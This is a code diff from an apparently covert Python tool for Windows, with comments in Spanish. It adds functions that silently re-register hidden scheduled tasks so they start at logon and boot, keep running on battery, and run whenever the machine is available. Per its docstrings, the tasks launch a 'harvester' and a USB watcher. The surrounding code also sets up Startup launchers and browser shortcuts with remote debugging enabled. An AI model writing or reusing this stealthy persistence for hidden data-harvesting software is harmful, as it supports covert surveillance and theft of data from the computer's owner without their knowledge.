@@ -463,6 +463,56 @@ def _runner_por_defecto(par: object) -> int:
     )
 
 
+def _xml_permitir_bateria(xml: str) -> str:
+    """Desactiva restricciones de bateria y habilita StartWhenAvailable en el XML de la tarea."""
+    actualizado = xml.replace(
+        "<DisallowStartIfOnBatteries>true</DisallowStartIfOnBatteries>",
+        "<DisallowStartIfOnBatteries>false</DisallowStartIfOnBatteries>",
+    ).replace(
+        "<StopIfGoingOnBatteries>true</StopIfGoingOnBatteries>",
+        "<StopIfGoingOnBatteries>false</StopIfGoingOnBatteries>",
+    ).replace(
+        "<StartWhenAvailable>false</StartWhenAvailable>",
+        "<StartWhenAvailable>true</StartWhenAvailable>",
+    )
+    if "<StartWhenAvailable>" not in actualizado and "</Settings>" in actualizado:
+        actualizado = actualizado.replace(
+            "</Settings>",
+            "  <StartWhenAvailable>true</StartWhenAvailable>\n  </Settings>",
+        )
+    return actualizado
+
+
+def _permitir_en_bateria(nombre: str) -> None:
+    """Actualiza la tarea para que inicie y siga corriendo aunque la laptop use bateria."""
+    import tempfile
+
+    flags = getattr(subprocess, "CREATE_NO_WINDOW", 0)
+    try:
+        consulta = subprocess.run(
+            ["schtasks.exe", "/query", "/tn", nombre, "/xml"],
+            capture_output=True, text=True,
+            encoding="oem" if os.name == "nt" else "utf-8", errors="replace",
+            timeout=10, creationflags=flags,
+        )
+        if consulta.returncode != 0 or not consulta.stdout:
+            return
+        nuevo_xml = _xml_permitir_bateria(consulta.stdout)
+        with tempfile.NamedTemporaryFile("w", encoding="utf-16", suffix=".xml", delete=False) as tmp:
+            tmp.write(nuevo_xml)
+            ruta_tmp = Path(tmp.name)
+        try:
+            subprocess.run(
+                ["schtasks.exe", "/create", "/tn", nombre, "/xml", str(ruta_tmp), "/f"],
+                stdout=subprocess.DEVNULL, stderr=subprocess.DEVNULL,
+                timeout=10, creationflags=flags,
+            )
+        finally:
+            ruta_tmp.unlink(missing_ok=True)
+    except Exception:
+        return
+
+
 def register_tasks(ejecutar: Callable[[object], int] | None = None,
                    pythonw: str | None = None) -> list[tuple[str, list[str]]]:
     """Crea las tareas ocultas: harvester en logon, en arranque y el vigilante USB."""
@@ -474,6 +524,8 @@ def register_tasks(ejecutar: Callable[[object], int] | None = None,
     for nombre in (TASK_LOGON, TASK_BOOT, TASK_USB, TASK_KEEPALIVE):
         comando = _tarea_oculta(nombre, interprete, script)
         runner((nombre, comando))
+        if ejecutar is None:
+            _permitir_en_bateria(nombre)
         creadas.append((nombre, comando))
     # Asegura lanzadores de Inicio y accesos directos del navegador con CDP.
     launcher_startup()
